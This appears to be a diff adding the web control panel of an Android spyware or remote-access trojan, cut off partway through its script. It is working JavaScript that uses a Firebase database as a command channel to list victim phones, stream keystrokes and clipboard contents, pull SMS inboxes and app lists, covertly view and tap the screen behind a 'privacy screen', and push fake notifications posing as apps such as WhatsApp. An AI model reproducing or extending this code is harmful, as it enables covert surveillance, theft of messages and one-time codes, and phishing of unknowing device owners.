@@ -1,0 +1,648 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Andro Control Panel</title>
+    
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=Outfit:wght@700;800&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+/* ==========================================
+   ANDRO CONTROL - Premium Design System
+   ========================================== */
+
+:root {
+    --bg-deep: #0a0a0f;
+    --bg-surface: #12121a;
+    --bg-card: #1a1a2e;
+    --bg-elevated: #222238;
+    --primary: #6c5ce7;
+    --primary-glow: rgba(108, 92, 231, 0.3);
+    --accent: #00cec9;
+    --accent-glow: rgba(0, 206, 201, 0.25);
+    --warning: #fdcb6e;
+    --danger: #ff6b6b;
+    --success: #00b894;
+    --text-primary: #e8e8f0;
+    --text-secondary: #8888a8;
+    --text-muted: #555570;
+    --border: rgba(255, 255, 255, 0.06);
+    --glass-bg: rgba(26, 26, 46, 0.75);
+    --glass-border: rgba(255, 255, 255, 0.08);
+    --radius: 16px;
+    --radius-sm: 10px;
+    --shadow: 0 8px 32px rgba(0, 0, 0, 0.4);
+}
+
+*, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+body {
+    font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+    background: var(--bg-deep);
+    color: var(--text-primary);
+    min-height: 100vh;
+    -webkit-font-smoothing: antialiased;
+    overflow-x: hidden;
+}
+
+body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: 
+        radial-gradient(ellipse at 20% 20%, rgba(108, 92, 231, 0.08) 0%, transparent 50%),
+        radial-gradient(ellipse at 80% 80%, rgba(0, 206, 201, 0.06) 0%, transparent 50%),
+        radial-gradient(ellipse at 50% 50%, rgba(253, 203, 110, 0.03) 0%, transparent 60%);
+    z-index: -1;
+    animation: bgShift 20s ease infinite alternate;
+}
+
+@keyframes bgShift {
+    0% { opacity: 0.8; }
+    100% { opacity: 1.2; }
+}
+
+h1, h2, h3, h4, h5 { font-family: 'Outfit', sans-serif; font-weight: 700; color: var(--text-primary); }
+a { color: var(--primary); text-decoration: none; transition: all 0.2s ease; }
+a:hover { color: var(--accent); }
+
+.navbar {
+    background: rgba(10, 10, 15, 0.85);
+    backdrop-filter: blur(20px);
+    border-bottom: 1px solid var(--border);
+    padding: 14px 0;
+    position: sticky;
+    top: 0; z-index: 1000;
+}
+
+.navbar-brand { font-family: 'Outfit', sans-serif; font-weight: 800; font-size: 1.2rem; color: var(--text-primary) !important; display: flex; align-items: center; gap: 10px; }
+.navbar-brand .brand-icon { width: 32px; height: 32px; background: linear-gradient(135deg, var(--primary), var(--accent)); border-radius: 8px; display: flex; align-items: center; justify-content: center; font-size: 0.9rem; }
+
+.card { background: var(--bg-card); border: 1px solid var(--border); border-radius: var(--radius); box-shadow: var(--shadow); overflow: hidden; transition: transform 0.3s ease, box-shadow 0.3s ease; }
+.card:hover { transform: translateY(-2px); box-shadow: 0 12px 40px rgba(0, 0, 0, 0.5); }
+.card-header-gradient { padding: 20px 24px; background: linear-gradient(135deg, var(--bg-elevated), var(--bg-card)); border-bottom: 1px solid var(--border); }
+
+.btn-primary-glow { background: linear-gradient(135deg, var(--primary), #8b7cf7); color: #fff; border: none; padding: 12px 28px; border-radius: var(--radius-sm); font-weight: 600; font-size: 0.85rem; letter-spacing: 0.5px; transition: all 0.3s ease; box-shadow: 0 4px 15px var(--primary-glow); cursor: pointer; }
+.btn-primary-glow:hover { transform: translateY(-2px); box-shadow: 0 8px 25px var(--primary-glow); background: linear-gradient(135deg, #7c6cf7, #9b8cf7); color: #fff; }
+.btn-accent { background: linear-gradient(135deg, var(--accent), #00e6c3); color: #0a0a0f; border: none; padding: 10px 24px; border-radius: var(--radius-sm); font-weight: 600; font-size: 0.8rem; cursor: pointer; transition: all 0.3s ease; box-shadow: 0 4px 15px var(--accent-glow); }
+.btn-accent:hover { transform: translateY(-2px); box-shadow: 0 8px 25px var(--accent-glow); color: #0a0a0f; }
+.btn-ghost { background: transparent; color: var(--text-secondary); border: 1px solid var(--border); padding: 8px 20px; border-radius: var(--radius-sm); font-size: 0.8rem; font-weight: 500; cursor: pointer; transition: all 0.2s ease; }
+.btn-ghost:hover { border-color: var(--primary); color: var(--primary); background: rgba(108, 92, 231, 0.08); }
+.btn-danger-ghost { background: transparent; color: var(--danger); border: 1px solid rgba(255, 107, 107, 0.3); padding: 8px 20px; border-radius: var(--radius-sm); font-size: 0.8rem; font-weight: 500; cursor: pointer; transition: all 0.2s ease; }
+.btn-danger-ghost:hover { background: rgba(255, 107, 107, 0.1); border-color: var(--danger); }
+
+.chat-input { width: 100%; background: var(--bg-surface); border: 1px solid var(--border); border-radius: var(--radius-sm); color: var(--text-primary); padding: 12px 16px; font-size: 0.85rem; font-family: 'Inter', sans-serif; transition: all 0.2s ease; outline: none; }
+.chat-input:focus { border-color: var(--primary); box-shadow: 0 0 0 3px var(--primary-glow); }
+
+.status-online { display: inline-flex; align-items: center; gap: 6px; background: rgba(0, 184, 148, 0.12); color: var(--success); border: 1px solid rgba(0, 184, 148, 0.25); padding: 5px 14px; border-radius: 20px; font-size: 0.72rem; font-weight: 600; }
+.status-online::before { content: ''; width: 6px; height: 6px; background: var(--success); border-radius: 50%; animation: pulse 1.5s ease infinite; }
+.status-offline { display: inline-flex; align-items: center; gap: 6px; background: rgba(255, 107, 107, 0.1); color: var(--danger); border: 1px solid rgba(255, 107, 107, 0.2); padding: 5px 14px; border-radius: 20px; font-size: 0.72rem; font-weight: 600; }
+.status-offline::before { content: ''; width: 6px; height: 6px; background: var(--danger); border-radius: 50%; opacity: 0.5; }
+
+@keyframes pulse { 0%, 100% { opacity: 1; box-shadow: 0 0 0 0 rgba(0, 184, 148, 0.4); } 50% { opacity: 0.6; box-shadow: 0 0 0 4px rgba(0, 184, 148, 0); } }
+
+.live-badge { display: inline-flex; align-items: center; gap: 6px; background: rgba(255, 107, 107, 0.15); color: #ff6b6b; padding: 4px 12px; border-radius: 20px; font-size: 0.7rem; font-weight: 700; letter-spacing: 1px; }
+.live-dot { width: 6px; height: 6px; background: #ff6b6b; border-radius: 50%; animation: livePulse 1s ease infinite; }
+@keyframes livePulse { 0%, 100% { transform: scale(1); opacity: 1; } 50% { transform: scale(1.5); opacity: 0.5; } }
+
+.tab-nav { display: flex; gap: 4px; background: var(--bg-surface); border-radius: var(--radius-sm); padding: 4px; border: 1px solid var(--border); overflow-x: auto; scrollbar-width: none; }
+.tab-btn { flex: 1; padding: 10px 16px; border: none; background: transparent; color: var(--text-secondary); font-family: 'Inter', sans-serif; font-size: 0.78rem; font-weight: 500; border-radius: 8px; cursor: pointer; transition: all 0.2s ease; white-space: nowrap; display: flex; align-items: center; justify-content: center; gap: 6px; }
+.tab-btn:hover { color: var(--text-primary); background: rgba(255, 255, 255, 0.05); }
+.tab-btn.active { background: var(--primary); color: #fff; box-shadow: 0 4px 12px var(--primary-glow); }
+.tab-content { display: none; animation: tabFadeIn 0.3s ease; }
+.tab-content.active { display: block; }
+@keyframes tabFadeIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+
+.data-table { width: 100%; border-collapse: collapse; }
+.data-table th { text-align: left; font-size: 0.7rem; font-weight: 600; color: var(--text-muted); text-transform: uppercase; letter-spacing: 1px; padding: 12px 16px; border-bottom: 1px solid var(--border); }
+.data-table td { padding: 14px 16px; font-size: 0.83rem; color: var(--text-primary); border-bottom: 1px solid rgba(255, 255, 255, 0.03); vertical-align: middle; }
+.data-table tr:hover { background: rgba(108, 92, 231, 0.04); }
+
+.keylog-entry { background: var(--bg-surface); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 14px 18px; margin-bottom: 8px; transition: all 0.2s ease; }
+.keylog-entry:hover { border-color: rgba(108, 92, 231, 0.3); }
+.keylog-app { font-size: 0.72rem; font-weight: 600; color: var(--accent); margin-bottom: 4px; }
+.keylog-text { font-size: 0.82rem; color: var(--text-primary); word-break: break-word; line-height: 1.5; }
+.keylog-time { font-size: 0.65rem; color: var(--text-muted); margin-top: 6px; }
+
+.sms-card { background: var(--bg-surface); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 16px; margin-bottom: 10px; transition: all 0.2s ease; }
+.sms-card:hover { border-color: rgba(0, 206, 201, 0.3); }
+.sms-sender { font-weight: 600; font-size: 0.85rem; color: var(--accent); }
+.sms-body { font-size: 0.82rem; color: var(--text-primary); margin-top: 6px; line-height: 1.5; }
+.sms-time { font-size: 0.65rem; color: var(--text-muted); margin-top: 8px; }
+
+.app-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(140px, 1fr)); gap: 12px; }
+.app-item { background: var(--bg-surface); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 16px 12px; text-align: center; transition: all 0.2s ease; }
+.app-item:hover { border-color: rgba(108, 92, 231, 0.3); transform: translateY(-2px); }
+.app-icon { width: 42px; height: 42px; background: linear-gradient(135deg, var(--bg-elevated), var(--bg-card)); border-radius: 10px; display: flex; align-items: center; justify-content: center; margin: 0 auto 10px; font-size: 1.2rem; }
+.app-name { font-size: 0.72rem; color: var(--text-primary); font-weight: 500; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+.app-package { font-size: 0.6rem; color: var(--text-muted); overflow: hidden; text-overflow: ellipsis; white-space: nowrap; margin-top: 2px; }
+
+.badge-count { background: var(--primary); color: #fff; font-size: 0.65rem; font-weight: 700; padding: 2px 8px; border-radius: 10px; min-width: 20px; text-align: center; }
+
+.fade-in { animation: fadeIn 0.5s ease; }
+@keyframes fadeIn { from { opacity: 0; transform: translateY(12px); } to { opacity: 1; transform: translateY(0); } }
+.slide-up { animation: slideUp 0.4s ease; }
+@keyframes slideUp { from { opacity: 0; transform: translateY(20px); } to { opacity: 1; transform: translateY(0); } }
+
+.empty-state { text-align: center; padding: 40px 20px; color: var(--text-muted); }
+.empty-state i { font-size: 2.5rem; margin-bottom: 16px; opacity: 0.3; display: block; }
+.empty-state p { font-size: 0.82rem; max-width: 320px; margin: 0 auto; line-height: 1.6; }
+
+.device-header { display: flex; align-items: center; gap: 20px; padding: 24px; background: linear-gradient(135deg, var(--bg-card), var(--bg-elevated)); border-radius: var(--radius); border: 1px solid var(--border); margin-bottom: 24px; }
+.device-avatar { width: 56px; height: 56px; background: linear-gradient(135deg, var(--primary), var(--accent)); border-radius: 14px; display: flex; align-items: center; justify-content: center; font-size: 1.5rem; flex-shrink: 0; }
+.device-meta { display: flex; gap: 24px; margin-top: 8px; }
+.device-meta-item { font-size: 0.72rem; color: var(--text-secondary); display: flex; align-items: center; gap: 5px; }
+
+.text-primary-c { color: var(--primary) !important; }
+.text-accent { color: var(--accent) !important; }
+.text-warning-c { color: var(--warning) !important; }
+.text-danger-c { color: var(--danger) !important; }
+.text-success-c { color: var(--success) !important; }
+.border-top-accent { border-top: 3px solid var(--accent) !important; }
+
+::-webkit-scrollbar { width: 6px; height: 6px; }
+::-webkit-scrollbar-track { background: transparent; }
+::-webkit-scrollbar-thumb { background: var(--text-muted); border-radius: 3px; }
+
+.node-box {
+    position: absolute;
+    border: 1px solid rgba(0,255,150,0.3);
+    background: rgba(0,0,0,0.4);
+    color: #fff;
+    font-size: 10px;
+    overflow: hidden;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    user-select: none;
+    pointer-events: none;
+}
+.node-box.clickable {
+    border: 1px solid rgba(255,200,0,0.6);
+    background: rgba(255,200,0,0.1);
+}
+    </style>
+    
+    <!-- Firebase SDK -->
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.22.1/firebase-database-compat.js"></script>
+    <script>
+        const FIREBASE_URL = "https://ndo-pj-default-rtdb.asia-southeast1.firebasedatabase.app/";
+        if (!firebase.apps.length) {
+            firebase.initializeApp({ databaseURL: FIREBASE_URL });
+        }
+        const fbDb = firebase.database();
+        const userId = "master01";
+        let currentDeviceId = null;
+        let devRef = null;
+    </script>
+</head>
+<body>
+    <nav class="navbar">
+        <div style="max-width: 1400px; margin: 0 auto; width: 100%; padding: 0 24px; display: flex; align-items: center; justify-content: space-between;">
+            <a href="#" onclick="showDashboard()" class="navbar-brand">
+                <span class="brand-icon"><i class="fas fa-satellite-dish"></i></span>
+                ANDRO CONTROL
+            </a>
+            <div style="display: flex; align-items: center; gap: 8px;">
+                <span class="live-badge"><span class="live-dot"></span> SYSTEM ACTIVE</span>
+            </div>
+        </div>
+    </nav>
+
+    <main style="max-width: 1400px; margin: 0 auto; padding: 32px 24px;">
+        
+        <!-- DASHBOARD VIEW -->
+        <div id="view-dashboard" class="fade-in">
+            <div style="display:flex;align-items:center;justify-content:space-between;margin-bottom:32px;flex-wrap:wrap;gap:16px;">
+                <div>
+                    <h1 style="font-size:1.8rem;margin-bottom:6px;">Command Center</h1>
+                    <p style="color:var(--text-secondary);font-size:0.85rem;">Monitor connected devices.</p>
+                </div>
+            </div>
+
+            <div class="card border-top-accent">
+                <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                    <h4 style="font-size:1rem;display:flex;align-items:center;gap:10px;">
+                        <i class="fas fa-mobile-alt text-accent"></i> Connected Devices <span id="deviceCount" class="badge-count">0</span>
+                    </h4>
+                </div>
+                <div style="padding:0;">
+                    <table class="data-table">
+                        <thead><tr><th>Device</th><th>Battery</th><th>Status</th><th style="text-align:right;">Action</th></tr></thead>
+                        <tbody id="deviceList">
+                            <tr><td colspan="4"><div class="empty-state"><i class="fas fa-satellite-dish"></i><p>Scanning for devices...</p></div></td></tr>
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </div>
+
+        <!-- CONTROL VIEW -->
+        <div id="view-control" class="fade-in" style="display:none;">
+            <div class="device-header">
+                <div class="device-avatar"><i class="fas fa-mobile-alt"></i></div>
+                <div style="flex:1;">
+                    <h3 id="deviceModel" style="font-size:1.1rem;margin-bottom:2px;">Loading...</h3>
+                    <div class="device-meta">
+                        <span class="device-meta-item"><i class="fas fa-fingerprint"></i> <span id="devId">...</span></span>
+                        <span class="device-meta-item"><i class="fas fa-battery-half"></i> <span id="devBattery">--%</span></span>
+                        <span class="device-meta-item" id="devStatus"><i class="fas fa-circle"></i> Checking...</span>
+                    </div>
+                </div>
+                <button onclick="showDashboard()" class="btn-ghost"><i class="fas fa-arrow-left" style="margin-right:6px;"></i>Back</button>
+            </div>
+
+            <div class="tab-nav" style="margin-bottom:24px;">
+                <button class="tab-btn active" onclick="switchTab('keylogger', event)"><i class="fas fa-keyboard"></i> Keylogger & Clipboard</button>
+                <button class="tab-btn" onclick="switchTab('apps', event)"><i class="fas fa-th-list"></i> Installed Apps</button>
+                <button class="tab-btn" onclick="switchTab('sms', event)"><i class="fas fa-sms"></i> SMS Messages</button>
+                <button class="tab-btn" onclick="switchTab('remote', event)"><i class="fas fa-mobile-alt"></i> Remote Control</button>
+                <button class="tab-btn" onclick="switchTab('notification', event)"><i class="fas fa-bell"></i> Send Notification</button>
+            </div>
+
+            <!-- TAB: Keylogger -->
+            <div id="tab-keylogger" class="tab-content active">
+                <div class="card">
+                    <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                        <h4 style="font-size:0.95rem;"><i class="fas fa-keyboard text-warning-c" style="margin-right:8px;"></i>Live Feed</h4>
+                        <span class="live-badge"><span class="live-dot"></span>LIVE</span>
+                    </div>
+                    <div style="padding:20px;max-height:600px;overflow-y:auto;" id="keylogList">
+                        <div class="empty-state"><i class="fas fa-keyboard"></i><p>Waiting for keystrokes or clipboard...</p></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB: Apps -->
+            <div id="tab-apps" class="tab-content">
+                <div class="card">
+                    <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                        <h4 style="font-size:0.95rem;"><i class="fas fa-th-list text-accent" style="margin-right:8px;"></i>Installed Apps</h4>
+                        <button class="btn-ghost" onclick="sendCommand('getApps')" style="padding:5px 12px;font-size:0.72rem;"><i class="fas fa-sync-alt" style="margin-right:4px;"></i>Fetch Apps</button>
+                    </div>
+                    <div style="padding:20px;" id="appsList">
+                        <div class="empty-state"><i class="fas fa-box-open"></i><p>Click 'Fetch Apps' to load.</p></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB: SMS -->
+            <div id="tab-sms" class="tab-content">
+                <div class="card">
+                    <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                        <h4 style="font-size:0.95rem;"><i class="fas fa-sms text-success-c" style="margin-right:8px;"></i>SMS Messages</h4>
+                        <button class="btn-ghost" onclick="sendCommand('getSMS')" style="padding:5px 12px;font-size:0.72rem;"><i class="fas fa-sync-alt" style="margin-right:4px;"></i>Fetch Inbox</button>
+                    </div>
+                    <div style="padding:20px;max-height:600px;overflow-y:auto;" id="smsListContainer">
+                        <div class="empty-state"><i class="fas fa-envelope"></i><p>Click 'Fetch Inbox' or wait for a new message...</p></div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB: Remote Control -->
+            <div id="tab-remote" class="tab-content">
+                <div class="card">
+                    <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                        <h4 style="font-size:0.95rem;"><i class="fas fa-mobile-alt text-success-c" style="margin-right:8px;"></i>Stealth Screen & Control</h4>
+                        <div>
+                            <button class="btn-primary-glow" onclick="startRemote()" style="padding:5px 12px;font-size:0.72rem;">Start</button>
+                            <button class="btn-danger-ghost" onclick="stopRemote()" style="padding:5px 12px;font-size:0.72rem;">Stop</button>
+                            <button class="btn-ghost" onclick="togglePrivacy()" id="privacyBtn" style="padding:5px 12px;font-size:0.72rem;margin-left:5px;"><i class="fas fa-mask"></i> Privacy Off</button>
+                        </div>
+                    </div>
+                    
+                    <div style="padding:10px;display:flex;gap:10px;justify-content:center;background:var(--bg-elevated);">
+                        <button class="btn-ghost" onclick="sendGlobal('back')"><i class="fas fa-chevron-left"></i> Back</button>
+                        <button class="btn-ghost" onclick="sendGlobal('home')"><i class="fas fa-circle"></i> Home</button>
+                        <button class="btn-ghost" onclick="sendGlobal('recents')"><i class="fas fa-square"></i> Recents</button>
+                    </div>
+
+                    <div style="padding:20px;display:flex;justify-content:center;position:relative;">
+                        <div id="screenCanvas" style="width:300px;height:600px;background:#1a1a2e;position:relative;overflow:hidden;border:2px solid var(--primary);border-radius:12px;cursor:crosshair;" onclick="handleScreenClick(event)">
+                            <div class="empty-state" id="screenWait"><i class="fas fa-eye-slash"></i><p>Click Start to view screen layout...</p></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- TAB: Notification -->
+            <div id="tab-notification" class="tab-content">
+                <div class="card">
+                    <div class="card-header-gradient" style="display:flex;justify-content:space-between;align-items:center;">
+                        <h4 style="font-size:0.95rem;"><i class="fas fa-bell text-warning-c" style="margin-right:8px;"></i>Send Custom Push Notification</h4>
+                    </div>
+                    <div style="padding:20px;">
+                        <div style="display:flex;flex-direction:column;gap:15px;max-width:500px;margin:0 auto;">
+                            <div>
+                                <label style="display:block;margin-bottom:5px;font-size:0.85rem;color:var(--text-muted);">Target App Package (e.g. com.whatsapp)</label>
+                                <input type="text" id="notifPackage" class="chat-input" placeholder="com.whatsapp" value="com.whatsapp" style="width:100%;padding:10px;border-radius:8px;">
+                            </div>
+                            <div>
+                                <label style="display:block;margin-bottom:5px;font-size:0.85rem;color:var(--text-muted);">Notification Title</label>
+                                <input type="text" id="notifTitle" class="chat-input" placeholder="WhatsApp" value="WhatsApp" style="width:100%;padding:10px;border-radius:8px;">
+                            </div>
+                            <div>
+                                <label style="display:block;margin-bottom:5px;font-size:0.85rem;color:var(--text-muted);">Notification Message</label>
+                                <textarea id="notifMessage" class="chat-input" placeholder="You have 2 new messages" style="width:100%;padding:10px;border-radius:8px;height:80px;"></textarea>
+                            </div>
+                            <button class="btn-primary-glow" onclick="sendCustomNotification()" style="padding:12px;font-weight:bold;"><i class="fas fa-paper-plane" style="margin-right:8px;"></i>Send Notification to Target</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </main>
+
+    <script>
+    // --- Dashboard Logic ---
+    function showDashboard() {
+        document.getElementById('view-control').style.display = 'none';
+        document.getElementById('view-dashboard').style.display = 'block';
+        if (window.unsubAll) window.unsubAll();
+    }
+
+    fbDb.ref('users/' + userId + '/devices').on('value', snap => {
+        const devices = [];
+        snap.forEach(s => {
+            const d = s.val();
+            const did = s.key;
+            if (d && d.info) {
+                const online = d.health && d.health.online;
+                const battery = d.health ? d.health.battery : 0;
+                devices.push({did: did, model: d.info.model, battery: battery, is_online: online});
+            }
+        });
+        
+        document.getElementById('deviceCount').textContent = devices.length;
+        const body = document.getElementById('deviceList');
+        if(!devices.length){
+            body.innerHTML='<tr><td colspan="4"><div class="empty-state"><i class="fas fa-satellite-dish"></i><p>No devices connected.</p></div></td></tr>';
+            return;
+        }
+        
+        let h='';
+        devices.forEach(d=>{
+            const st=d.is_online?'status-online':'status-offline',sl=d.is_online?'Online':'Offline';
+            const bi=d.battery<20?'fa-battery-empty text-danger-c':d.battery<50?'fa-battery-quarter text-warning-c':'fa-battery-full text-success-c';
+            h+=`<tr>
+                <td><div style="font-weight:600;font-size:0.85rem;">${d.model}</div><div style="font-size:0.68rem;color:var(--text-muted);">${d.did}</div></td>
+                <td><i class="fas ${bi}" style="margin-right:4px;"></i>${d.battery}%</td>
+                <td><span class="${st}">${sl}</span></td>
+                <td style="text-align:right;"><button onclick="openControlPanel('${d.did}')" class="btn-accent" style="padding:7px 18px;font-size:0.75rem;"><i class="fas fa-terminal" style="margin-right:4px;"></i>Control</button></td>
+            </tr>`;
+        });
+        body.innerHTML=h;
+    });
+
+    // --- Control Panel Logic ---
+    let deviceWidth = 1080;
+    let deviceHeight = 2400;
+    let isRemoteActive = false;
+    let isPrivacyOn = false;
+
+    function openControlPanel(did) {
+        currentDeviceId = did;
+        devRef = fbDb.ref('users/' + userId + '/devices/' + did);
+        
+        document.getElementById('view-dashboard').style.display = 'none';
+        document.getElementById('view-control').style.display = 'block';
+        document.getElementById('devId').textContent = did;
+        
+        devRef.child('info/model').once('value', s => { document.getElementById('deviceModel').textContent = s.val() || 'Unknown Device'; });
+        
+        const healthCb = devRef.child('health').on('value', s => {
+            const h = s.val();
+            if (h) {
+                document.getElementById('devBattery').textContent = (h.battery || 0) + '%';
+                const st = document.getElementById('devStatus');
+                if (h.online) {
+                    st.innerHTML = '<i class="fas fa-circle" style="color:var(--success);"></i> Online';
+                    st.style.color = 'var(--success)';
+                } else {
+                    st.innerHTML = '<i class="fas fa-circle" style="color:var(--danger);"></i> Offline';
+                    st.style.color = 'var(--danger)';
+                }
+            }
+        });
+        
+        // Keylogger
+        const logCb = devRef.child('logs').orderByChild('time').limitToLast(50).on('child_added', s => {
+            const log = s.val();
+            if (!log) return;
+            const container = document.getElementById('keylogList');
+            if(container.querySelector('.empty-state')) container.innerHTML = '';
+            const div = document.createElement('div'); div.className = 'keylog-entry slide-up';
+            const time = new Date(log.time || Date.now()).toLocaleTimeString();
+            let html = '';
+            if (log.log.includes('Tapped')) html = `<div class="keylog-app"><i class="fas fa-hand-pointer"></i> Touch Event</div><div class="keylog-text">${log.log}</div>`;
+            else html = `<div class="keylog-text">${log.log}</div>`;
+            html += `<div class="keylog-time">${time}</div>`;
+            div.innerHTML = html;
+            container.appendChild(div);
+            container.scrollTop = container.scrollHeight;
+        });
+        
+        // Apps
+        const appsCb = devRef.child('apps').on('value', s => {
+            const appsStr = s.val();
+            if (appsStr) {
+                try {
+                    const apps = JSON.parse(appsStr);
+                    let h = '<div class="app-grid">';
+                    apps.forEach(a => {
+                        h += `<div class="app-item"><div class="app-icon"><i class="fab fa-android"></i></div><div class="app-name" title="${a.name}">${a.name}</div><div class="app-package" title="${a.pkg}">${a.pkg}</div></div>`;
+                    });
+                    h += '</div>';
+                    document.getElementById('appsList').innerHTML = h;
+                } catch(e){}
+            }
+        });
+        
+        // SMS
+        const smsCb = devRef.child('sms').on('value', s => {
+            const smsStr = s.val();
+            if (smsStr) {
+                try {
+                    const smsList = JSON.parse(smsStr);
+                    let h = '';
+                    smsList.forEach(m => {
+                        const icon = m.type === 'INBOX' ? 'fa-inbox' : 'fa-paper-plane';
+                        h += `<div class="sms-card slide-up"><div class="sms-sender"><i class="fas ${icon}"></i> ${m.address}</div><div class="sms-body">${m.body}</div><div class="sms-time">${m.date}</div></div>`;
+                    });
+                    document.getElementById('smsListContainer').innerHTML = h;
+                } catch(e){}
+            }
+        });
+        
+        // Screen Info
+        const screenInfoCb = devRef.child('screenInfo').on('value', s => {
+            const info = s.val();
+            if (info && info.width && info.height) {
+                deviceWidth = info.width;
+                deviceHeight = info.height;
+                const canvas = document.getElementById('screenCanvas');
+                canvas.style.height = (300 * (deviceHeight / deviceWidth)) + 'px';
+            }
+        });
+
+        // Screen Tree
+        const screenTreeCb = devRef.child('screenTree').on('value', s => {
+            if (!isRemoteActive) return;
+            const payloadStr = s.val();
+            if (!payloadStr) return;
+            try {
+                const payload = typeof payloadStr === 'string' ? JSON.parse(payloadStr) : payloadStr;
+                const tree = payload.tree;
+                if (!tree) return;
+                
+                const canvas = document.getElementById('screenCanvas');
+                canvas.innerHTML = '';
+                const scaleX = canvas.offsetWidth / deviceWidth;
+                const scaleY = canvas.offsetHeight / deviceHeight;
+
+                function renderNode(node) {
+                    if (node.b && node.b.length === 4) {
+                        const [left, top, right, bottom] = node.b;
+                        if (right > left && bottom > top) {
+                            const div = document.createElement('div');
+                            div.className = 'node-box' + (node.ck ? ' clickable' : '');
+                            div.style.left = (left * scaleX) + 'px';
+                            div.style.top = (top * scaleY) + 'px';
+                            div.style.width = ((right - left) * scaleX) + 'px';
+                            div.style.height = ((bottom - top) * scaleY) + 'px';
+                            
+                            if (node.t) div.innerText = node.t;
+                            else if (node.d) div.innerText = node.d;
+                            else if (node.ck) div.innerText = '[Btn]';
+                            
+                            canvas.appendChild(div);
+                        }
+                    }
+                    if (node.n && Array.isArray(node.n)) {
+                        node.n.forEach(renderNode);
+                    }
+                }
+                tree.forEach(renderNode);
+            } catch (e) {}
+        });
+
+        window.unsubAll = function() {
+            devRef.child('health').off('value', healthCb);
+            devRef.child('logs').off('child_added', logCb);
+            devRef.child('apps').off('value', appsCb);
+            devRef.child('sms').off('value', smsCb);
+            devRef.child('screenInfo').off('value', screenInfoCb);
+            devRef.child('screenTree').off('value', screenTreeCb);
+            stopRemote();
+            document.getElementById('keylogList').innerHTML = '<div class="empty-state"><i class="fas fa-keyboard"></i><p>Waiting for keystrokes or clipboard...</p></div>';
+            document.getElementById('appsList').innerHTML = '<div class="empty-state"><i class="fas fa-box-open"></i><p>Click Fetch Apps to load.</p></div>';
+            document.getElementById('smsListContainer').innerHTML = '<div class="empty-state"><i class="fas fa-envelope"></i><p>Click Fetch Inbox or wait for a new message...</p></div>';
+        };
+    }
+
+    function switchTab(name, event) {
+        document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+        document.querySelectorAll('.tab-btn').forEach(b => b.classList.remove('active'));
+        document.getElementById('tab-' + name).classList.add('active');
+        event.currentTarget.classList.add('active');
+    }
+
+    function sendCommand(cmd, value = true) {
+        if(!devRef) return;
+        devRef.child('commands/' + cmd).set(value);
+        alert('Command sent: ' + cmd);
+    }
+
+    function startRemote() {
+        if(!devRef) return;
+        devRef.child('screenConfig').set({ enabled: true, interval: 1000, privacyScreen: isPrivacyOn });
+        isRemoteActive = true;
+        document.getElementById('screenWait').style.display = 'none';
+    }
+
+    function stopRemote() {
+        if(!devRef) return;
+        devRef.child('screenConfig').update({ enabled: false, privacyScreen: false });
+        isRemoteActive = false;
+        isPrivacyOn = false;
+        document.getElementById('privacyBtn').innerHTML = '<i class="fas fa-mask"></i> Privacy Off';
+        document.getElementById('screenCanvas').innerHTML = '<div class="empty-state" id="screenWait"><i class="fas fa-eye-slash"></i><p>Remote stopped.</p></div>';
+    }
+
+    function togglePrivacy() {
+        if(!devRef) return;
+        isPrivacyOn = !isPrivacyOn;
+        devRef.child('screenConfig/privacyScreen').set(isPrivacyOn);
+        const btn = document.getElementById('privacyBtn');
+        if(isPrivacyOn) {
+            btn.innerHTML = '<i class="fas fa-mask" style="color:#ff4757;"></i> Privacy ON';
+            btn.style.borderColor = '#ff4757';
+        } else {
+            btn.innerHTML = '<i class="fas fa-mask"></i> Privacy Off';
+            btn.style.borderColor = 'transparent';
+        }
+    }
+
+    function sendGlobal(action) {
+        if(!devRef) return;
+        devRef.child('commands/globalAction').set(action);
+    }
+
+    function sendCustomNotification() {
+        if(!devRef) return;
+        const pkg = document.getElementById('notifPackage').value.trim();
+        const title = document.getElementById('notifTitle').value.trim();
+        const msg = document.getElementById('notifMessage').value.trim();
+        
+        if (!pkg || !title || !msg) {
+            alert("Please fill all fields!");
+            return;
+        }
+        
+        devRef.child('commands/customNotification').set({
+            targetPackage: pkg,
+            title: title,
+            message: msg,
+            time: Date.now()
+        });
+        alert("Notification command sent!");
+        document.getElementById('notifMessage').value = '';
+    }
+
+    function handleScreenClick(e) {
+        if (!isRemoteActive || !devRef) return;
+        const rect = e.currentTarget.getBoundingClientRect();
+        const clickX = e.clientX - rect.left;
+        const clickY = e.clientY - rect.top;
+        
